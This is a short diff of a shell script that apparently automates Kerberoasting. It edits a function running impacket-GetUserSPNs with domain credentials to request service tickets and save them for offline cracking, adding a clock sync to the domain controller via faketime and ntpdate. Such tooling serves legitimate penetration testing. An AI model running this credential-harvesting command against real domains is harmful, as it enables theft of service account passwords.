@@ -29,7 +29,7 @@ fi
 
 request_spn() {
 
-impacket-GetUserSPNs "$DOMAIN"/"$USERNAME":"$PASSWORD" -request -outputfile "$OUTPUT_FILE"
+faketime "$(sudo ntpdate -q $DC_IP | awk '{print $1, $2}')" impacket-GetUserSPNs "$DOMAIN"/"$USERNAME":"$PASSWORD" -dc-ip $DC_IP -request -outputfile "$OUTPUT_FILE"
 
 }
 
